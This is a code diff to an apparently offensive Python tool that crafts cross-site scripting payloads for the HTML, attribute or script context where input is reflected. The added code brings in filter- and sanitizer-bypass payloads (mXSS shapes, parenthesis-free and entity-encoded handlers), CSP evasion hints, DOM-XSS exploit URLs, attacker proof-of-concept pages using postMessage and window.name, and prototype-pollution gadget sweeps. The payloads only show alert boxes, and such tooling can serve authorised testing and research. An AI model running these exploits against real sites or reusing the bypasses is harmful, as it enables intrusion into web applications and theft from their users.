@@ -5,6 +5,9 @@
   xss-craft -f findings/xss/probe.jsonl --only LIKELY --top 8
   xss-craft --context 'attr-double:value@input' --survive '"=()' --encoded '<>'
   xss-craft --context js-string-single --survive "'();/" --csp "script-src 'self'"
+  xss-craft --dom findings/xss/dom.jsonl [--poc-dir findings/xss/poc]   # exploit URLs / attacker PoC
+        pages for dom-xss-scan SINK-HITs (per source & sink type) and a gadget sweep for PP-SOURCEs
+  add --json to any mode for machine-readable candidates
 
 For each reflection it uses the exact context (html-text, attr-double:href(dangerous-attr)@a,
 js-string-single, rcdata(textarea), css, html-comment, ...) and the per-character survival
@@ -17,6 +20,7 @@ Each line ends with a ready test URL (payload placed in the reflecting param).
 Payloads are proof-only (alert(document.domain) / print()).
 """
 import json, os, re, sys, urllib.parse, importlib.machinery, importlib.util
+sys.dont_write_bytecode = True
 
 HERE = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 PROBED = set("<>\"'`\\(){}$;/=")
@@ -42,12 +46,20 @@ def curated(ctx):
         (f"<img src=x onerror={P}>", ""), (f"<svg onload={P}>", ""),
         (f"<details open ontoggle={P}>", "beats img/svg blocklists"),
         (f"<input autofocus onfocus={P}>", ""),
+        (f"<svg/onload={P}>", "slash instead of space (beats \\s+on\\w+= filters)"),
+        (f"<img/src/onerror={P}>", "no spaces at all"),
+        (f"<svg\x0conload={P}>", "form-feed separator"),
         (f"<x style=display:block;content-visibility:auto oncontentvisibilityautostatechange={P}>", "exotic event, auto, all browsers"),
         ("<svg onload=alert`1`>", "no parentheses"),
         ("<svg onload=onerror=alert;throw/**/document.domain>", "no parentheses (throw trick)"),
         (f"<math><mtext><table><mglyph><style><img src=x onerror={P}>", "mXSS shape for old sanitizers (ch.05)"),
         (f"<iframe srcdoc=\"<img src=x onerror=parent.{P}>\">", "srcdoc = separate parse"),
         (f"<a href=javascript:{P}>click</a>", "needs a click"),
+        (f"<iframe srcdoc=\"<img src=x o&#110;error=parent.{P}>\">", "handler name entity-encoded in srcdoc: beats raw on\\w+= regex (lab u06)"),
+        (f"<svg><a><animate attributeName=href values=javascript:{P} /><text x=20 y=20>click</text></a></svg>",
+         "click; javascript: lives in values= not href= (beats href/src filters, lab u05)"),
+        (f"x<noscript><style></noscript><img src=x onerror={P}></style></noscript>",
+         "mXSS vs DOMParser/server sanitizers (scripting off); keep the leading x (lab u07)"),
     ]
     if base in ("html-text", "tag-inner") or base.startswith("rcdata") or base in ("html-comment", "css"):
         prefix = {"html-text": "", "tag-inner": ">"}.get(base, "")
@@ -65,6 +77,8 @@ def curated(ctx):
         for p, n in tagbreak:
             add(prefix + p, n, "click" in n)
         add("{{constructor.constructor('alert(document.domain)')()}}", "only if AngularJS/Vue renders this text (CSTI)")
+        add("{{alert(document.domain)}}", "generic client-side template engines (no quotes needed)")
+        add("${alert(document.domain)}", "template-literal style engines")
     elif base.startswith("attr-"):
         q = {"attr-double": '"', "attr-single": "'", "attr-unquoted": ""}[base.split(":")[0]]
         dangerous = "dangerous-attr" in ctx
@@ -74,7 +88,9 @@ def curated(ctx):
                 "entities decode inside attributes -> break the JS string in the handler")
             add(f"');{P}//", "handler like go('INPUT')")
             add(f"&#39;);{P}//", "same, entity-encoded quote")
-        if dangerous and attr in ("href", "src", "action", "formaction", "data", "xlink:href"):
+        NAV = ("a", "area", "iframe", "frame", "embed", "object", "form", "button", "input", "base", "svg", "math", "")
+        inert = tag in ("link", "meta", "style", "title", "head", "script")   # not rendered / not focusable
+        if dangerous and attr in ("href", "src", "action", "formaction", "data", "xlink:href") and tag in NAV:
             add(f"javascript:{P}", "click for href/action; auto for iframe/embed/object src")
             add("javascript:alert&lpar;document.domain&rpar;", "entity-encoded parens")
             add("java&#x09;script:alert(document.domain)", "tab inside the scheme")
@@ -86,15 +102,16 @@ def curated(ctx):
             add("&lt;img src=x onerror=parent.alert(document.domain)&gt;", "srcdoc decodes entities")
         if q:
             add(f"{q}><img src=x onerror={P}>", "break out of attribute and tag")
-            add(f"{q} autofocus onfocus={P} x={q}", "stay in the tag")
-            add(f"{q} onfocus={P} autofocus tabindex=1 x={q}", "")
             add(f"{q} style=display:block;content-visibility:auto oncontentvisibilityautostatechange={P} x={q}",
-                "auto even in <link>/<meta>/hidden inputs (ch.13)")
+                "auto; lab-verified on <link> in BODY and on type=hidden inputs (Chrome); not in <head>")
+            if not inert:
+                add(f"{q} autofocus onfocus={P} x={q}", "stay in the tag")
+                add(f"{q} onfocus={P} autofocus tabindex=1 x={q}", "")
             if tag in ("input", "meta", "link") or "hidden" in ctx:
                 add(f"{q} hidden=until-found id=hbxbm onbeforematch={P} x={q}", "then append #hbxbm to the URL (Firefox; test Chrome)")
                 add(f"{q} accesskey=x onclick={P} x={q}", "hidden input: Alt+Shift+X", True)
                 add(f"{q} popover id=hbxp onbeforetoggle={P} x={q}", "needs a popovertarget button (reuse the page's id)", True)
-            add(f"{q} onmouseover={P} x={q}", "hover", True)
+            if not inert: add(f"{q} onmouseover={P} x={q}", "hover", True)
         else:
             add(f" onfocus={P} autofocus x", "needs a space (or %09/%0c)")
             add(f"><img src=x onerror={P}>", "")
@@ -111,7 +128,9 @@ def curated(ctx):
             add(f"\\{q}-{P}//", "if the quote gets backslash-escaped but backslash doesn't")
             add(f"</script><img src=x onerror={P}>", "HTML parser closes the script first")
             add(f"{q}-alert`1`-{q}", "no parentheses")
-            add(f"{q}-[onerror=alert][0]+-{{}}+-[throw/**/1]-{q}", "parentheses AND backtick free (corpus has more)")
+            add(f"{q}\nthrow onerror=alert,document.domain//", "no ( ) ; ` — newline ends the statement (ASI); lab-verified u02")
+            add(f"{q}-location={q}javascript:alert\\x28document.domain\\x29{q}-{q}", "no ( ) — \\x28 decoded inside the string literal")
+            add(f"{q}-Function`alert\\x28document.domain\\x29```-{q}", "no ( ) — Function tagged template (cooked string decodes \\x28)")
         if q == "`":
             add("${" + P + "}", "template interpolation"); add(f"`-{P}-`", "")
     return L
@@ -134,7 +153,7 @@ def corpus_extra(ctx, survive, encoded, G, top):
         out = [p["code"] for p in idx["payloads"] if p["context"] == "js_string_single"]
     elif base.startswith("attr-") and ":" in base and base.split(":")[1].startswith("on"):
         out = [p["code"] for p in idx["payloads"] if p["context"] == "event_handler_js_string_single"]
-    elif base.startswith("attr-") and "dangerous-attr" in ctx:
+    elif base.startswith("attr-") and "dangerous-attr" in ctx and tag not in ("link", "meta", "script", "img", "source", "video", "audio"):
         out = [p["code"] for p in idx["payloads"] if p["context"] == "attribute_href"]
     elif base.startswith("attr-double"):
         out = [p["code"] for p in idx["payloads"] if p["context"] == "attribute_double"]
@@ -166,14 +185,14 @@ def put(url, param, payload):
     else: q.append((param, payload))
     return urllib.parse.urlunsplit(s._replace(query=urllib.parse.urlencode(q, quote_via=urllib.parse.quote)))
 
-def craft(rec, top, G):
+def craft(rec, top, G, col=None):
     survive, encoded = rec.get("survive", ""), rec.get("encoded", "")
     print("=" * 100)
     print(f"{rec.get('url','(manual)')}  param={rec.get('param') or rec.get('header','?')}  verdicts={rec.get('verdicts','')}")
     print(f"survive: {survive or '-'}   encoded: {encoded or '-'}   csp: {rec.get('csp','?')}")
     if rec.get("header"):
         print("  header reflection: self-only unless cached/stored -> chapter 07 cache poisoning / 13 G"); return
-    csp_raw = rec.get("csp_raw")
+    csp_raw = rec.get("csp_raw"); blocks_inline = False
     if csp_raw and G:
         F, gad, _ = G.analyse_csp(csp_raw)
         hi = [f for f in F if f[0] in ("HIGH", "MED")]
@@ -184,9 +203,21 @@ def craft(rec, top, G):
         for g in gad[:4]: print(f"     gadget on {g['host']}: {g['gadget'][:160]}")
     for ctx in dict.fromkeys(rec.get("contexts") or []):
         print(f"\n  context: {ctx}")
+        if blocks_inline:
+            if ctx.startswith("js-"):
+                print("   ** inside an existing (trusted/nonced) <script>: CSP does NOT apply — these fire as-is")
+            else:
+                print("   ** CSP blocks inline handlers here: payloads below prove injection only; for execution use"
+                      " the CSP routes above (base-uri, gadgets, nonce theft via dangling markup, chapters 04/11/12)")
         shown = dropped = 0
         graded = []
-        for p, note, inter in curated(ctx):
+        cur = curated(ctx)
+        if rec.get("transform") == "uppercase" and not ctx.startswith("js-"):
+            ENT = "".join(f"&#{ord(ch)};" for ch in P)
+            cur = [(p.replace(P, ENT).replace("alert`1`", "&#97;&#108;&#101;&#114;&#116;`1`"), "UPPER-CASED input: handler entity-encoded", i)
+                   for p, n, i in cur if P in p or "alert`1`" in p]
+            print("   ** input is upper-cased: tags/attrs are case-insensitive, JS isn't -> entity-encoded handlers")
+        for p, note, inter in cur:
             g, extra = grade(p, survive, encoded)
             if not g: dropped += 1; continue
             graded.append((g != "OK", inter, p, note, g, extra))
@@ -198,15 +229,111 @@ def craft(rec, top, G):
             print(f"   {flag:<22} {p}{'   # ' + note if note else ''}")
             u = put(rec.get("url"), rec.get("param"), p)
             if u: print(f"   {'':<22} -> {u}")
+            if col is not None and u:
+                col.append({"target": rec.get("url"), "param": rec.get("param"), "context": ctx, "grade": g,
+                            "payload": p, "url": u + ("#hbxbm" if "id=hbxbm" in p else ""), "interact": inter, "src": "curated"})
         if dropped: print(f"   ({dropped} curated payload(s) dropped: need encoded chars)")
         ex = corpus_extra(ctx, survive, encoded, G, max(3, top // 2))
         if ex:
             print("   corpus:")
             for c, g, extra in ex:
                 print(f"   {g + ('(needs ' + ''.join(sorted(extra)) + ')' if extra else ''):<22} {c[:220]}")
+                u = put(rec.get("url"), rec.get("param"), c)
+                if col is not None and u:
+                    col.append({"target": rec.get("url"), "param": rec.get("param"), "context": ctx, "grade": g,
+                                "payload": c, "url": u, "interact": True, "src": "corpus"})
         if not shown and not ex:
             print("   nothing survives for a script payload -> try: other encodings (ch.06), double-decoding,"
                   " Unicode overflow/normalization (ch.13), or scriptless (ch.12)")
+
+# ------------------------------------------------------------------ DOM exploitation
+HTML_SINKS = ("innerHTML", "outerHTML", "insertAdjacentHTML", "document.write", "document.writeln",
+              "createContextualFragment", "setHTMLUnsafe", "jQuery", "iframe.srcdoc")
+JS_SINKS = ("eval", "Function()", "setTimeout(string)", "setInterval(string)", "script.text",
+            "script.textContent", "setAttribute(on")
+URL_SINKS = ("a.href", "form.action", "iframe.src", "embed.src", "object.data", "window.open", "location.assign",
+             "location.replace", "navigation", "setAttribute(href", "setAttribute(src", "setAttribute(action",
+             "setAttribute(formaction", "setAttribute(data", "setAttribute(xlink:href")
+IMG = "<img src=x onerror=alert(document.domain)>"
+PP_GADGETS = [("innerHTML", IMG), ("html", IMG), ("srcdoc", "<script>alert(document.domain)</script>"),
+              ("content", IMG), ("template", IMG), ("text", "alert(document.domain)"), ("src", "data:,alert(document.domain)//"),
+              ("url", "data:,alert(document.domain)//"), ("href", "javascript:alert(document.domain)"),
+              ("onload", "alert(document.domain)"), ("onerror", "alert(document.domain)"),
+              ("sourceURL", "\u2028\u2029alert(document.domain)"), ("context", IMG), ("div", None)]
+
+def payloads_for(sink, value, tag):
+    if sink.startswith(HTML_SINKS):
+        pre = value.split(tag)[0] if tag in value else ""
+        out = [IMG, "<svg onload=alert(document.domain)>"]
+        if pre.count('"') % 2: out.insert(0, '"><img src=x onerror=alert(document.domain)>')
+        if pre.count("'") % 2: out.insert(0, "'><img src=x onerror=alert(document.domain)>")
+        return out
+    if sink.startswith(JS_SINKS):
+        return ["alert(document.domain)", "'-alert(document.domain)-'", '"-alert(document.domain)-"',
+                "`-alert(document.domain)-`", "';alert(document.domain)//", '";alert(document.domain)//']
+    if sink.startswith(URL_SINKS) or "location" in sink:
+        return ["javascript:alert(document.domain)", "javascript:alert(document.domain)//"]
+    if sink.startswith("script.src") or sink.startswith("setAttribute(src)@SCRIPT"):
+        return ["data:,alert(document.domain)//"]
+    return []
+
+def place(target, source, payload, pocdir, n):
+    """-> dict with url (+hash_after) or a PoC file for sources needing an attacker page."""
+    base = target.split("#")[0]
+    if source.startswith("query:"):
+        return {"url": put(target, source[6:], payload)}
+    if source == "hash":
+        return {"url": base + "#" + urllib.parse.quote(payload, safe="")}
+    if source == "hash/":
+        return {"url": base + "#/" + urllib.parse.quote(payload, safe="")}
+    if source == "hashchange":
+        return {"url": base, "hash_after": "#/" + payload}
+    if source in ("window.name", "referrer") or source.startswith("postMessage:"):
+        os.makedirs(pocdir, exist_ok=True)
+        fn = os.path.join(pocdir, f"poc-{n}.html"); P = json.dumps(payload); T = json.dumps(target)
+        if source == "window.name":
+            body = f"<script>window.name={P};location={T};</script>"
+        elif source == "referrer":
+            body = f"<script>if(!location.search)location.search='?'+encodeURIComponent({P});else location={T};</script>"
+        else:
+            shape = source.split(":", 1)[1]
+            msg = {"string": P, "jsonstr": json.dumps(json.dumps({"data": payload, "html": payload, "url": payload, "type": "hbx"})),
+                   "json": json.dumps({"data": payload, "html": payload, "message": payload, "url": payload,
+                                       "type": payload, "action": payload, "payload": {"html": payload}})}[shape]
+            body = (f"<iframe id=f src={T} width=800 height=400></iframe><script>f.onload=()=>"
+                    f"setTimeout(()=>f.contentWindow.postMessage({msg},'*'),500)</script>")
+        open(fn, "w").write("<!doctype html><!-- hackbot PoC: open in YOUR browser only -->\n" + body + "\n")
+        return {"poc": fn, "note": "same-origin referrer only (cross-origin sends just the origin)" if source == "referrer" else ""}
+    return None
+
+def dom_exploits(path, pocdir):
+    cands, seen, n = [], set(), 0
+    for line in open(path):
+        try: r = json.loads(line)
+        except Exception: continue
+        if r.get("kind") == "SINK-HIT":
+            for p in payloads_for(r.get("sink", ""), r.get("value", ""), r.get("tag", "")):
+                k = (r["target"], r["source"], p)
+                if k in seen: continue
+                seen.add(k); n += 1
+                pl = place(r["target"], r["source"], p, pocdir, n)
+                if pl: cands.append({"target": r["target"], "source": r["source"], "sink": r["sink"], "payload": p, **pl})
+        elif r.get("kind") == "PP-SOURCE":
+            syn = r["syntax"][0]
+            for prop, val in PP_GADGETS:
+                if val is None: continue
+                key = syn.replace("[x]", f"[{prop}]").replace(".x", f".{prop}")
+                base = r["target"].split("#")[0]
+                qs = urllib.parse.quote(key, safe="[]._") + "=" + urllib.parse.quote(val, safe="")
+                u = (base + ("&" if "?" in base else "?") + qs) if r["source"] == "query" else \
+                    (base + "#" + ("?" if r["source"] == "hash-q" else "") + qs)
+                if (u, prop) in seen: continue
+                seen.add((u, prop))
+                cands.append({"target": r["target"], "source": "pp:" + r["source"], "sink": "gadget:" + prop, "payload": key + "=" + val, "url": u})
+        elif r.get("kind") == "CSPT-CANDIDATE":
+            cands.append({"target": r["target"], "source": r["source"], "sink": r["sink"], "payload": None,
+                          "note": "CSPT: point ../ at a same-origin response you control (upload, user JSON, open redirect) — manual (ch.13 F)"})
+    return cands
 
 def main():
     a = sys.argv[1:]
@@ -216,12 +343,28 @@ def main():
             i = a.index(n); v = a[i + 1]; del a[i:i + 2]; return v
         return d
     top = int(opt("--top", "6")); only = opt("--only")
+    as_json = "--json" in a
+    if as_json: a.remove("--json")
+    dom = opt("--dom")
+    if dom:
+        c = dom_exploits(dom, opt("--poc-dir", os.path.join(HERE, "findings", "xss", "poc")))
+        if as_json: print(json.dumps(c, indent=1)); return
+        for x in c:
+            print(f"[{x['source']} -> {x['sink']}] {x['payload'] or ''}\n   {x.get('url') or x.get('poc') or ''}"
+                  f"{'  then location.hash=' + x['hash_after'] if x.get('hash_after') else ''}{'  # ' + x['note'] if x.get('note') else ''}")
+        return
     ctx = opt("--context"); G = gadgets_mod()
+    col = [] if as_json else None
+    if as_json:
+        import io, contextlib
+        _quiet = contextlib.redirect_stdout(io.StringIO()); _quiet.__enter__()
     if ctx:
         enc = opt("--encoded", ""); sv = opt("--survive", "")
         if not enc: enc = "".join(c for c in PROBED if c not in sv)
         craft({"contexts": [ctx], "survive": sv, "encoded": enc, "csp": "manual", "csp_raw": opt("--csp"),
-               "url": opt("--url"), "param": opt("--param")}, top, G); return
+               "url": opt("--url"), "param": opt("--param")}, top, G, col)
+        if as_json: _quiet.__exit__(None, None, None); print(json.dumps(col, indent=1))
+        return
     f = opt("-f", os.path.join(HERE, "findings", "xss", "probe.jsonl"))
     if not os.path.exists(f): sys.exit(f"no {f} — run bin/xss-probe first, or use --context")
     seen = set()
@@ -232,7 +375,8 @@ def main():
         if k in seen: continue
         seen.add(k)
         if only and not any(only in v for v in r.get("verdicts", [])): continue
-        craft(r, top, G)
+        craft(r, top, G, col)
+    if as_json: _quiet.__exit__(None, None, None); print(json.dumps(col, indent=1))
 
 if __name__ == "__main__":
     try: main()
